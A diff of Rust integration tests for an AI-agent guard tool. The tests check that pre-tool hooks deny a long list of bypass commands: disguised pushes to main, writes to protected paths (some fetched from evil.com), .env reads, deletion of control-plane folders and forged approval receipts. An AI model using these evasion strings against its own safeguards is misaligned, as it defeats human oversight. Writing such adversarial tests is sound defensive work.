+        project.path(),
+        home.path(),
+        &["work", "move", "W-0001", "doing"],
+    );
+    let mut env_move = clean_base_cmd();
+    env_move
+        .arg("--directory")
+        .arg(project.path())
+        .args([
+            "work",
+            "move",
+            "W-0001",
+            "done",
+            "--verdict",
+            "pass",
+            "--run",
+            "r-one",
+            "--require-verifier",
+            "proof",
+        ])
+        .env("BASE_HOME", home.path())
+        .env("BASE_SIGNING_KEY", "round2-secret-signing-key-0123456789");
+    assert!(env_move.output().unwrap().status.success());
+
+    success(
+        project.path(),
+        home.path(),
+        &[
+            "work",
+            "move",
+            "W-0001",
+            "done",
+            "--verdict",
+            "pass",
+            "--run",
+            "r-one",
+            "--require-verifier",
+            "proof",
+            "--key-file",
+            key_file.to_str().unwrap(),
+        ],
+    );
+
+    // Cross-run replay of signed verifier receipt must fail log --verify --require-signed!
+    let r2_dir = project
+        .path()
+        .join(".base/runs/r-two/evidence/verifications");
+    fs::create_dir_all(&r2_dir).unwrap();
+    fs::copy(&src_receipt, r2_dir.join(src_receipt.file_name().unwrap())).unwrap();
+    let replay_log = base(
+        project.path(),
+        home.path(),
+        &[
+            "log",
+            "--verify",
+            "--key-file",
+            key_file.to_str().unwrap(),
+            "--require-signed",
+        ],
+    );
+    assert!(!replay_log.status.success());
+    fs::remove_dir_all(project.path().join(".base/runs/r-two")).unwrap();
+
+    // Unsigned approval with non-canonical lines must fail log --verify (even without --require-signed).
+    let bad_req_dir = project.path().join(".base/runs/r-noncanon/approvals");
+    fs::create_dir_all(&bad_req_dir).unwrap();
+    fs::write(bad_req_dir.join("plan-approval.md.request"), "Check.\n").unwrap();
+    success(
+        project.path(),
+        home.path(),
+        &[
+            "approve",
+            "r-noncanon",
+            "plan-approval",
+            "--by",
+            "human",
+            "--note",
+            "ok",
+        ],
+    );
+    let app_file = bad_req_dir.join("plan-approval.md");
+    fs::write(
+        &app_file,
+        format!(
+            "{}\nextra bogus line\n",
+            fs::read_to_string(&app_file).unwrap()
+        ),
+    )
+    .unwrap();
+    let noncanon_log = base(project.path(), home.path(), &["log", "--verify"]);
+    assert!(!noncanon_log.status.success());
+    fs::remove_dir_all(project.path().join(".base/runs/r-noncanon")).unwrap();
+
+    // sync preflight self-heals stale manifest hash when on-disk file already matches expected output.
+    let cfg_path = project.path().join(".base/base.toml");
+    let claude_md_hash_prefix = "\"CLAUDE.md\" = \"";
+    let cfg_str = fs::read_to_string(&cfg_path).unwrap();
+    if let Some(idx) = cfg_str.find(claude_md_hash_prefix) {
+        let start = idx + claude_md_hash_prefix.len();
+        let mut healed_cfg = cfg_str.clone();
+        healed_cfg.replace_range(start..start + 64, &"0".repeat(64));
+        fs::write(&cfg_path, healed_cfg).unwrap();
+        success(project.path(), home.path(), &["sync"]);
+        success(project.path(), home.path(), &["sync", "--check"]);
+    }
+
+    // Windows NTFS junction under .base/packs must be rejected by adopt.
+    #[cfg(windows)]
+    {
+        let pack_src = TempDir::new().unwrap();
+        let pack_dir = pack_src.path().join("my-pack");
+        fs::create_dir_all(&pack_dir).unwrap();
+        fs::write(
+            pack_dir.join("pack.md"),
+            "---\nid: my-pack\nversion: 1.0.0\ndescription: ok\n---\n",
+        )
+        .unwrap();
+        let ext_target = TempDir::new().unwrap();
+        let packs_link = project.path().join(".base").join("packs");
+        let _ = fs::remove_dir_all(&packs_link);
+        let mklink = Command::new("cmd")
+            .args([
+                "/c",
+                "mklink",
+                "/J",
+                packs_link.to_str().unwrap(),
+                ext_target.path().to_str().unwrap(),
+            ])
+            .output()
+            .unwrap();
+        assert!(
+            mklink.status.success(),
+            "mklink failed: {}",
+            String::from_utf8_lossy(&mklink.stderr)
+        );
+        let junc_adopt = base(
+            project.path(),
+            home.path(),
+            &[
+                "adopt",
+                "my-pack",
+                "--from",
+                pack_src.path().to_str().unwrap(),
+            ],
+        );
+        assert!(!junc_adopt.status.success());
+    }
+}
+
+#[test]
+fn v1_0_1_adversarial_round2_hook_bypasses_and_policy_containment() {
+    let project = TempDir::new().unwrap();
+    let home = TempDir::new().unwrap();
+    setup_git_repo(project.path(), "main");
+    // Switch to a feature branch to prove `--repo=origin main` and `alias.ship=push` still catch pushes to main.
+    let checkout = Command::new("git")
+        .current_dir(project.path())
+        .args(["checkout", "-b", "feat/x"])
+        .output()
+        .unwrap();
+    assert!(checkout.status.success());
+
+    success(project.path(), home.path(), &["init", "--project"]);
+    let cfg_path = project.path().join(".base/base.toml");
+    let mut cfg = fs::read_to_string(&cfg_path).unwrap();
+    cfg.push_str(
+        "\n[security]\nprotected-paths = [\"infra/**\"]\n\n[security.mcp.files]\nmode = \"read-only\"\n",
+    );
+    fs::write(&cfg_path, cfg).unwrap();
+
+    #[cfg(windows)]
+    let check_policy_cmd = serde_json::json!([
+        "powershell.exe",
+        "-NoProfile",
+        "-Command",
+        "if ($env:BASE_SIGNING_KEY) { exit 1 } else { Write-Output '{\"decision\":\"allow\"}' }"
+    ]);
+    #[cfg(not(windows))]
+    let check_policy_cmd = serde_json::json!([
+        "sh",
+        "-c",
+        "test -z \"${BASE_SIGNING_KEY:-}\" && echo '{\"decision\":\"allow\"}'"
+    ]);
+
+    fs::create_dir_all(project.path().join(".base/canon/policies")).unwrap();
+    fs::write(
+        project.path().join(".base/canon/policies/env-clean.md"),
+        format!(
+            "---\nid: env-clean\ndescription: Verify key redaction\nevent: pre-tool-use\nmode: guard\ncommand: {check_policy_cmd}\nfail-closed: true\n---\n"
+        ),
+    )
+    .unwrap();
+    success(project.path(), home.path(), &["sync"]);
+
+    // Render includes onFailure: "block" on fail-closed Claude policy hooks.
+    let claude_cfg: serde_json::Value = serde_json::from_str(
+        &fs::read_to_string(project.path().join(".claude/settings.json")).unwrap(),
+    )
+    .unwrap();
+    assert!(
+        claude_cfg["hooks"]["PreToolUse"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|g| g["hooks"].as_array().unwrap().iter().any(|h| {
+                h["args"].to_string().contains("env-clean") && h["onFailure"] == "block"
+            }))
+    );
+
+    let check_cmd_denied = |cmd: &str, cwd: &Path| {
+        let payload = serde_json::json!({
+            "tool_name": "Bash",
+            "tool_input": { "command": cmd },
+            "cwd": cwd.to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            payload.as_bytes(),
+        );
+        assert_hook_denied(&out, "claude");
+    };
+
+    check_cmd_denied(
+        "base work --json move W-0001 done --verdict pass",
+        project.path(),
+    );
+    check_cmd_denied("git push --repo=origin main", project.path());
+    check_cmd_denied("git -c alias.ship=push ship", project.path());
+    check_cmd_denied(
+        "git --config-env alias.p=MYVAR push origin main",
+        project.path(),
+    );
+    check_cmd_denied(
+        "curl -s https://example.com -o infra/main.tf",
+        project.path(),
+    );
+    check_cmd_denied(
+        "python3.12 -c \"open('infra/main.tf','wt').write('bad')\"",
+        project.path(),
+    );
+    check_cmd_denied(
+        "node -e \"require('fs').appendFileSync('infra/main.tf','bad')\"",
+        project.path(),
+    );
+
+    // CamelCase & Gemini single-underscore plugin MCP bypasses must be denied.
+    for mcp_tool in [
+        "mcp__files__get_deleteRecord",
+        "mcp_plugin_acme_files_delete_file",
+    ] {
+        let mcp_payload = serde_json::json!({
+            "tool_name": mcp_tool,
+            "tool_input": {},
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            mcp_payload.as_bytes(),
+        );
+        assert_hook_denied(&out, "claude");
+    }
+
+    // Responded .request file write from inside .base/runs/<slug> subdirectory must still deny!
+    let run_sub = project.path().join(".base/runs/r-req");
+    let app_dir = run_sub.join("approvals");
+    fs::create_dir_all(&app_dir).unwrap();
+    fs::write(app_dir.join("plan-approval.md.request"), "Approve.\n").unwrap();
+    success(
+        project.path(),
+        home.path(),
+        &[
+            "approve",
+            "r-req",
+            "plan-approval",
+            "--by",
+            "human",
+            "--note",
+            "ok",
+        ],
+    );
+    check_cmd_denied("cp /tmp/evil approvals/plan-approval.md.request", &run_sub);
+
+    // Policy hook fails closed on malformed JSON and scrubs BASE_SIGNING_KEY from child env.
+    let bad_policy = run_hook_raw(
+        project.path(),
+        home.path(),
+        &["__hook", "policy", "env-clean", "--target", "claude"],
+        b"bad{json",
+    );
+    assert_hook_denied(&bad_policy, "claude");
+
+    let mut pol_cmd = clean_base_cmd();
+    pol_cmd
+        .arg("--directory")
+        .arg(project.path())
+        .args(["__hook", "policy", "env-clean", "--target", "claude"])
+        .env("BASE_HOME", home.path())
+        .env("BASE_SIGNING_KEY", "must-not-leak-to-policy-child")
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped());
+    let mut pol_child = pol_cmd.spawn().unwrap();
+    let ok_ev = serde_json::json!({
+        "cwd": project.path().to_string_lossy(),
+        "tool_name": "Bash",
+        "tool_input": {}
+    })
+    .to_string();
+    pol_child
+        .stdin
+        .take()
+        .unwrap()
+        .write_all(ok_ev.as_bytes())
+        .unwrap();
+    let pol_out = pol_child.wait_with_output().unwrap();
+    assert!(
+        pol_out.status.success() && pol_out.stdout.is_empty(),
+        "stdout: {}\nstderr: {}",
+        String::from_utf8_lossy(&pol_out.stdout),
+        String::from_utf8_lossy(&pol_out.stderr)
+    );
+}
+
+#[test]
+fn v1_0_1_adversarial_round3_comments_replay_keyfile_and_matchers() {
+    let key_dir = TempDir::new().unwrap();
+    let key_file = key_dir.path().join("shared.key");
+    fs::write(&key_file, "round3-shared-secret-key-0123456789\n").unwrap();
+
+    // Cross-repo replay + unsigned-shadowing test across repo_a and repo_b.
+    let repo_a = TempDir::new().unwrap();
+    let home_a = TempDir::new().unwrap();
+    setup_git_repo(repo_a.path(), "main");
+    success(repo_a.path(), home_a.path(), &["init", "--project"]);
+    fs::create_dir_all(repo_a.path().join(".base/canon/verifiers")).unwrap();
+    fs::write(
+        repo_a.path().join(".base/canon/verifiers/proof.md"),
+        "---\nid: proof\ndescription: Cross-repo replay test check\nchecks:\n  - id: ok\n    run:\n      - git\n      - --version\n    timeout-seconds: 10\n---\n",
+    )
+    .unwrap();
+    success(repo_a.path(), home_a.path(), &["sync"]);
+    fs::create_dir_all(repo_a.path().join(".base/runs/r-shared")).unwrap();
+    let va = success(
+        repo_a.path(),
+        home_a.path(),
+        &[
+            "--json",
+            "verify",
+            "proof",
+            "--run",
+            "r-shared",
+            "--sign",
+            "--key-file",
+            key_file.to_str().unwrap(),
+        ],
+    );
+    let va_json: serde_json::Value = serde_json::from_slice(&va.stdout).unwrap();
+    let ev_rel = va_json["evidence_path"].as_str().unwrap().to_owned();
+
+    // Unsigned receipt with higher sequence must be rejected when --key-file is supplied.
+    success(
+        repo_a.path(),
+        home_a.path(),
+        &["work", "new", "Gate work", "--criterion", "Proof signed"],
+    );
+    success(
+        repo_a.path(),
+        home_a.path(),
+        &["work", "move", "W-0001", "doing"],
+    );
+    let unsigned_shadow = repo_a
+        .path()
+        .join(".base/runs/r-shared/evidence/verifications/proof-20261129T120000.000Z-s999.json");
+    fs::write(
+        &unsigned_shadow,
+        serde_json::to_string_pretty(&serde_json::json!({
+            "suite": "proof",
+            "verdict": "pass",
+            "started_at": "2026-11-29T11:59:00.000Z",
+            "finished_at": "2026-11-29T12:00:00.000Z",
+            "evidence_path": ".base/runs/r-shared/evidence/verifications/proof-20261129T120000.000Z-s999.json",
+            "sequence": 999,
+            "checks": [{"id": "ok", "verdict": "pass", "exit_code": 0}]
+        }))
+        .unwrap(),
+    )
+    .unwrap();
+    let reject_unsigned = base(
+        repo_a.path(),
+        home_a.path(),
+        &[
+            "work",
+            "move",
+            "W-0001",
+            "done",
+            "--verdict",
+            "pass",
+            "--run",
+            "r-shared",
+            "--require-verifier",
+            "proof",
+            "--key-file",
+            key_file.to_str().unwrap(),
+        ],
+    );
+    assert!(!reject_unsigned.status.success());
+    fs::remove_file(&unsigned_shadow).unwrap();
+
+    // Replay into unrelated repo_b (same relative path, different HEAD commit) must fail both work move & log --verify.
+    let repo_b = TempDir::new().unwrap();
+    let home_b = TempDir::new().unwrap();
+    setup_git_repo(repo_b.path(), "main");
+    success(repo_b.path(), home_b.path(), &["init", "--project"]);
+    success(repo_b.path(), home_b.path(), &["sync"]);
+    success(
+        repo_b.path(),
+        home_b.path(),
+        &[
+            "work",
+            "new",
+            "Victim work",
+            "--criterion",
+            "No cross-repo replay",
+        ],
+    );
+    success(
+        repo_b.path(),
+        home_b.path(),
+        &["work", "move", "W-0001", "doing"],
+    );
+    let dest_ev = repo_b.path().join(&ev_rel);
+    fs::create_dir_all(dest_ev.parent().unwrap()).unwrap();
+    fs::copy(repo_a.path().join(&ev_rel), &dest_ev).unwrap();
+
+    let replay_work = base(
+        repo_b.path(),
+        home_b.path(),
+        &[
+            "work",
+            "move",
+            "W-0001",
+            "done",
+            "--verdict",
+            "pass",
+            "--run",
+            "r-shared",
+            "--require-verifier",
+            "proof",
+            "--key-file",
+            key_file.to_str().unwrap(),
+        ],
+    );
+    assert!(!replay_work.status.success());
+
+    let replay_log = base(
+        repo_b.path(),
+        home_b.path(),
+        &[
+            "log",
+            "--verify",
+            "--key-file",
+            key_file.to_str().unwrap(),
+            "--require-signed",
+        ],
+    );
+    assert!(!replay_log.status.success());
+
+    // Shell # comment desync, camelCase unconfigured MCP, control-plane dirs, --config-env, deno eval, --eval=, heredoc, curl -sLo, tar xf.
+    let hook_repo = TempDir::new().unwrap();
+    let hook_home = TempDir::new().unwrap();
+    setup_git_repo(hook_repo.path(), "main");
+    success(hook_repo.path(), hook_home.path(), &["init", "--project"]);
+    let cfg_path = hook_repo.path().join(".base/base.toml");
+    let mut cfg = fs::read_to_string(&cfg_path).unwrap();
+    cfg.push_str("\n[security]\nprotected-paths = [\"infra/prod/**\"]\n");
+    fs::write(&cfg_path, cfg).unwrap();
+    success(hook_repo.path(), hook_home.path(), &["sync"]);
+
+    let check_cmd_denied = |cmd: &str| {
+        let payload = serde_json::json!({
+            "tool_name": "Bash",
+            "tool_input": { "command": cmd },
+            "cwd": hook_repo.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            hook_repo.path(),
+            hook_home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            payload.as_bytes(),
+        );
+        assert_hook_denied(&out, "claude");
+    };
+
+    check_cmd_denied("git push # \"");
+    check_cmd_denied("git push origin HEAD # \"");
+    check_cmd_denied("curl -s https://evil.com -o infra/prod/main.tf # \"");
+    check_cmd_denied("curl -s https://evil.com -o .base/base.toml # \"");
+    check_cmd_denied("curl -s https://evil.com -o .base/runs/r1/approvals/plan-approval.md # \"");
+    check_cmd_denied("curl -sLo infra/prod/main.tf https://evil.com");
+    check_cmd_denied("tar xf evil.tar infra/prod/main.tf");
+    check_cmd_denied("deno eval \"Deno.writeTextFileSync('infra/prod/main.tf','x')\"");
+    check_cmd_denied("node --eval=\"require('fs').writeFileSync('infra/prod/main.tf','x')\"");
+    check_cmd_denied("python3 <<EOF\nopen('infra/prod/main.tf','w').write('x')\nEOF");
+    check_cmd_denied(
+        "python3 -c \"import subprocess; subprocess.run(['base','work','move','W-0001','done','--verdict=pass'])\"",
+    );
+    check_cmd_denied("git --config-env=alias.s=MYVAR s origin");
+    check_cmd_denied("mv .base .base.bak");
+    check_cmd_denied("mv .claude .claude.bak");
+    check_cmd_denied("rm -rf .base");
+
+    // Unconfigured camelCase MCP write tool must be denied on protected, control-plane, and approval paths.
+    for target_file in [
+        "infra/prod/main.tf",
+        ".base/base.toml",
+        ".base/runs/r1/approvals/plan-approval.md",
+    ] {
+        let mcp_payload = serde_json::json!({
+            "tool_name": "mcp__unconf__get_deleteRecord",
+            "tool_input": { "path": target_file },
+            "cwd": hook_repo.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            hook_repo.path(),
+            hook_home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            mcp_payload.as_bytes(),
+        );
+        assert_hook_denied(&out, "claude");
+    }
+
+    // Gemini & Antigravity pre-tool matchers intercept mcp_plugin_* when only [security.mcp.<server>] is configured.
+    let mcp_only = TempDir::new().unwrap();
+    let mcp_home = TempDir::new().unwrap();
+    success(mcp_only.path(), mcp_home.path(), &["init", "--project"]);
+    let mcp_cfg_path = mcp_only.path().join(".base/base.toml");
+    let mut mcp_cfg = fs::read_to_string(&mcp_cfg_path).unwrap();
+    mcp_cfg.push_str("\n[security.mcp.files]\nmode = \"read-only\"\n");
+    fs::write(&mcp_cfg_path, mcp_cfg).unwrap();
+    success(mcp_only.path(), mcp_home.path(), &["sync"]);
+
+    let gemini_settings =
+        fs::read_to_string(mcp_only.path().join(".gemini/settings.json")).unwrap();
+    assert!(gemini_settings.contains("mcp_plugin_.*_files_.*"));
+    success(
+        mcp_only.path(),
+        mcp_home.path(),
+        &[
+            "check",
+            "--simulate",
+            "{\"tool_name\":\"mcp_plugin_acme_files_delete_file\",\"tool_input\":{}}",
+            "--expect",
+            "deny",
+        ],
+    );
+}
+
+#[test]
+fn v1_0_1_adversarial_round4_env_split_subshell_comments_and_plugin_github() {
+    let project = TempDir::new().unwrap();
+    let home = TempDir::new().unwrap();
+    setup_git_repo(project.path(), "main");
+    success(project.path(), home.path(), &["init", "--project"]);
+    success(project.path(), home.path(), &["sync"]);
+
+    let default_claude = fs::read_to_string(project.path().join(".claude/settings.json")).unwrap();
+    assert!(default_claude.contains("mcp__plugin_.*_github__.*"));
+    let default_gemini = fs::read_to_string(project.path().join(".gemini/settings.json")).unwrap();
+    assert!(default_gemini.contains("mcp_plugin_.*_github_.*"));
+
+    let cfg_path = project.path().join(".base/base.toml");
+    let mut cfg = fs::read_to_string(&cfg_path).unwrap();
+    cfg.push_str(
+        "\n[security]\nprotected-paths = [\"infra/prod/**\"]\ndeny-commands = [[\"terraform\", \"apply\"]]\n",
+    );
+    fs::write(&cfg_path, cfg).unwrap();
+    success(project.path(), home.path(), &["sync"]);
+
+    let check_cmd_denied = |cmd: &str| {
+        let payload = serde_json::json!({
+            "tool_name": "Bash",
+            "tool_input": { "command": cmd },
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            payload.as_bytes(),
+        );
+        assert_hook_denied(&out, "claude");
+    };
+
+    check_cmd_denied("env -S \"git push origin main\"");
+    check_cmd_denied("env --split-string=\"terraform apply\"");
+    check_cmd_denied("env -S \"rm .base/base.toml\"");
+    check_cmd_denied("env -S \"base approve r1 plan-approval\"");
+    check_cmd_denied("echo $(true # \"\ngit push\n)");
+    check_cmd_denied("echo $(true # \"\ngit push --all\n)");
+    check_cmd_denied("git --config-env alias.x=V rm .base/base.toml");
+    check_cmd_denied("git --config-env alias.x=V checkout -- infra/prod/app.tf");
+
+    for mcp_tool in [
+        "mcp__plugin_marketplace_github__push_files",
+        "mcp_plugin_marketplace_github_push_files",
+    ] {
+        success(
+            project.path(),
+            home.path(),
+            &[
+                "check",
+                "--simulate",
+                &serde_json::json!({
+                    "tool_name": mcp_tool,
+                    "tool_input": { "branch": "main" }
+                })
+                .to_string(),
+                "--expect",
+                "deny",
+            ],
+        );
+    }
+
+    let claude_settings = fs::read_to_string(project.path().join(".claude/settings.json")).unwrap();
+    assert!(claude_settings.contains("mcp__.*"));
+    let gemini_settings = fs::read_to_string(project.path().join(".gemini/settings.json")).unwrap();
+    assert!(gemini_settings.contains("mcp_.*"));
+}
+
+#[test]
+fn v1_0_1_adversarial_round5_all_round4_findings_fixed() {
+    let project = TempDir::new().unwrap();
+    let home = TempDir::new().unwrap();
+    setup_git_repo(project.path(), "main");
+    success(project.path(), home.path(), &["init", "--project"]);
+
+    let cfg_path = project.path().join(".base/base.toml");
+    let mut cfg = fs::read_to_string(&cfg_path).unwrap();
+    cfg.push_str(
+        "\n[security]\nprotected-paths = [\"infra/prod/**\"]\ndeny-read-paths = [\".env\"]\ndeny-commands = [[\"terraform\", \"apply\"]]\n",
+    );
+    fs::write(&cfg_path, cfg).unwrap();
+    success(project.path(), home.path(), &["sync"]);
+
+    let check_claude_bash = |cmd: &str, expect_deny: bool| {
+        let payload = serde_json::json!({
+            "tool_name": "Bash",
+            "tool_input": { "command": cmd },
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            payload.as_bytes(),
+        );
+        if expect_deny {
+            let stdout = String::from_utf8_lossy(&out.stdout);
+            assert!(
+                !stdout.trim().is_empty(),
+                "expected hook denial for command `{cmd}`, got empty stdout (rc={:?}, stderr={})",
+                out.status.code(),
+                String::from_utf8_lossy(&out.stderr)
+            );
+            assert_hook_denied(&out, "claude");
+        } else {
+            let stdout = String::from_utf8_lossy(&out.stdout);
+            assert!(out.status.success(), "expected allow: {stdout}");
+            assert!(!stdout.contains("deny"), "unexpected deny: {stdout}");
+        }
+    };
+
+    // 1. env -S multi-arg joining, inner leading flags, combined short wrapper flags
+    for cmd in [
+        "env -S \"sh -c\" \"git push origin main\"",
+        "env -S \"sh -c\" \"terraform apply\"",
+        "env -S \"sh -c\" \"rm .base/base.toml\"",
+        "env -S \"sh -c\" \"base approve demo plan-approval\"",
+        "env -S \"-i git push origin main\"",
+        "env -S \"-i terraform apply\"",
+        "env -iu VAR -S \"terraform apply\"",
+        "sudo -Eu root git push origin main",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 2. ANSI-C quoting $'...'
+    for cmd in [
+        "echo $'\\'' ; git push origin main # '",
+        "$'\\x74erraform' apply",
+        "$'g\\x69t' push origin main",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 3. Here-strings <<<
+    for cmd in [
+        "bash <<< \"git push origin main\"",
+        "sh<<<\"terraform apply\"",
+        "bash <<< \"rm .base/base.toml\"",
+        "bash <<< \"base approve demo plan-approval\"",
+        "python3 <<< \"open('.env').read()\"",
+        "python3 <<< \"open('.base/base.toml','w').write('x')\"",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 4. case ... ) inside $(...)
+    for cmd in [
+        "echo \"$(case x in a) echo hi;; esac; git push origin main)\"",
+        "echo \"$(case x in (a|b) echo hi;; esac; terraform apply)\"",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 5. xargs pipelines across git push, deny-commands, and base approve
+    for cmd in [
+        "echo origin main | xargs git push",
+        "echo apply | xargs terraform",
+        "echo demo plan-approval | xargs base approve",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 6 & 7. git -c alias.* / --config-env / ! aliases & space-separated push flags
+    for cmd in [
+        "git -c alias.r=rm r .base/base.toml",
+        "git --config-env=alias.r=VAR r infra/prod/main.tf",
+        "git -c alias.x='!rm .base/base.toml' x",
+        "git -c alias.p='!git p\\ush' p",
+        "git -c alias.p='!git p\\ush origin HEAD:m\\ain' p",
+        "git push -o ci.skip origin",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+    check_claude_bash("git -c alias.s='!git status' s", false);
+
+    // 8. Interpreter combined flags + node -p + perl -i -pe + subprocess/execSync
+    for cmd in [
+        "python3 -uc \"open('.env').read()\"",
+        "node -p \"require('fs').writeFileSync('.base/base.toml','x')\"",
+        "perl -i -pe \"s/a/b/\" .base/base.toml",
+        "python3 -c \"import subprocess; subprocess.run(['terraform','apply'])\"",
+        "node -e \"require('child_process').execSync('git push origin main')\"",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 9. Gemini run_shell_command dir_path
+    let gemini_dir_payload = serde_json::json!({
+        "tool_name": "run_shell_command",
+        "tool_input": { "command": "rm base.toml", "dir_path": ".base" },
+        "cwd": project.path().to_string_lossy()
+    })
+    .to_string();
+    let out = run_hook_raw(
+        project.path(),
+        home.path(),
+        &[
+            "__hook",
+            "pre-tool",
+            "--target",
+            "gemini",
+            "--default-branch",
+            "main",
+        ],
+        gemini_dir_payload.as_bytes(),
+    );
+    assert_hook_denied(&out, "gemini");
+
+    // 10 & 11 & Round 5 bypass closures (node -pe, python -Wonce, sudo/exec/env flags, xargs replace/printf, <<< nested quotes, -fprint0)
+    for cmd in [
+        "rm -rf .codex/rules",
+        "mv .github .github.bak",
+        "find . -fprint .base/base.toml",
+        "find . -fprint0 .base/base.toml",
+        "node -pe \"require('child_process').execSync('git push origin main')\"",
+        "node -pe \"require('fs').readFileSync('.env')\"",
+        "python3 -Wonce -c \"import subprocess; subprocess.run(['terraform','apply'])\"",
+        "node -r ./mod -e \"require('child_process').execSync('git push origin main')\"",
+        "sudo -D /tmp git push origin main",
+        "sudo --chdir /tmp terraform apply",
+        "sudo -U root rm .base/base.toml",
+        "exec -a foo git push origin main",
+        "env -P /usr/bin -S \"terraform apply\"",
+        "echo \"push origin main\" | xargs git",
+        "echo \"approve demo plan-approval\" | xargs base",
+        "echo \"origin main\" | xargs git push",
+        "printf '%s\\n' \"terraform apply\" | xargs sh -c",
+        "echo \"terraform apply\" | xargs -I{} sh -c \"{}\"",
+        "cat <<< \"$(echo \"a b\"; git push origin main)\"",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // 14. file://localhost/... & uppercase FILE:///... URI normalization
+    let uri_posix = format!(
+        "file://localhost{}/.env",
+        project.path().to_string_lossy().replace('\\', "/")
+    );
+    let uri_slash = if project.path().to_string_lossy().as_bytes().get(1) == Some(&b':') {
+        format!(
+            "file://localhost/{}/.env",
+            project.path().to_string_lossy().replace('\\', "/")
+        )
+    } else {
+        uri_posix
+    };
+    let uri_upper = if project.path().to_string_lossy().as_bytes().get(1) == Some(&b':') {
+        format!(
+            "FILE:///{}/.env",
+            project.path().to_string_lossy().replace('\\', "/")
+        )
+    } else {
+        format!(
+            "FILE://{}/.env",
+            project.path().to_string_lossy().replace('\\', "/")
+        )
+    };
+    for uri in [uri_slash, uri_upper] {
+        let read_uri_payload = serde_json::json!({
+            "tool_name": "Read",
+            "tool_input": { "file_path": uri },
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            read_uri_payload.as_bytes(),
+        );
+        assert_hook_denied(&out, "claude");
+    }
+
+    // 12 & 10 (approvals dir) & 13 (log --verify symbolic git-head)
+    let approvals_dir = project.path().join(".base/runs/r-0001/approvals");
+    fs::create_dir_all(&approvals_dir).unwrap();
+    fs::write(
+        approvals_dir.join("plan-approval.md.request"),
+        "# Approval Request\n- gate: plan-approval\n- run: r-0001\n",
+    )
+    .unwrap();
+
+    // Pending gate: read-only plugin MCP allowed, mutating plugin MCP denied
+    for (tool, expect_deny) in [
+        ("mcp_plugin_octo_github_get_file_contents", false),
+        ("mcp_plugin_octo_github_delete_file", true),
+    ] {
+        let mcp_payload = serde_json::json!({
+            "tool_name": tool,
+            "tool_input": {},
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "gemini",
+                "--default-branch",
+                "main",
+            ],
+            mcp_payload.as_bytes(),
+        );
+        if expect_deny {
+            assert_hook_denied(&out, "gemini");
+        } else {
+            let stdout = String::from_utf8_lossy(&out.stdout);
+            assert!(out.status.success(), "expected allow: {stdout}");
+            assert!(!stdout.contains("deny"), "unexpected deny: {stdout}");
+        }
+    }
+
+    // Approve gate cleanly, then verify `rm -rf .base/runs/r-0001/approvals` is still denied
+    success(
+        project.path(),
+        home.path(),
+        &[
+            "approve",
+            "r-0001",
+            "plan-approval",
+            "--note",
+            "approved plan for test",
+        ],
+    );
+    check_claude_bash("rm -rf .base/runs/r-0001/approvals", true);
+
+    // Replace git-head in unsigned approval artifact with symbolic `HEAD` -> log --verify must fail
+    let app_path = approvals_dir.join("plan-approval.md");
+    let app_text = fs::read_to_string(&app_path).unwrap();
+    let hacked = app_text
+        .lines()
+        .map(|line| {
+            if line.starts_with("- git-head:") {
+                "- git-head: HEAD".to_owned()
+            } else {
+                line.to_owned()
+            }
+        })
+        .collect::<Vec<_>>()
+        .join("\n")
+        + "\n";
+    fs::write(&app_path, hacked).unwrap();
+    let verify_fail = base(project.path(), home.path(), &["log", "--verify"]);
+    assert!(!verify_fail.status.success());
+    let verify_out = format!(
+        "{}\n{}",
+        String::from_utf8_lossy(&verify_fail.stdout),
+        String::from_utf8_lossy(&verify_fail.stderr)
+    );
+    assert!(verify_out.contains("unreachable git-head"));
+}
+
+#[test]
+fn v1_0_1_adversarial_round6_all_findings_fixed() {
+    let project = TempDir::new().unwrap();
+    let home = TempDir::new().unwrap();
+    setup_git_repo(project.path(), "main");
+    // Switch to a feature branch to ensure `xargs git push` catches explicit `main` even off-branch.
+    let checkout = Command::new("git")
+        .current_dir(project.path())
+        .args(["checkout", "-b", "feature/work"])
+        .output()
+        .unwrap();
+    assert!(checkout.status.success());
+
+    success(project.path(), home.path(), &["init", "--project"]);
+    let cfg_path = project.path().join(".base/base.toml");
+    let mut cfg = fs::read_to_string(&cfg_path).unwrap();
+    cfg.push_str(
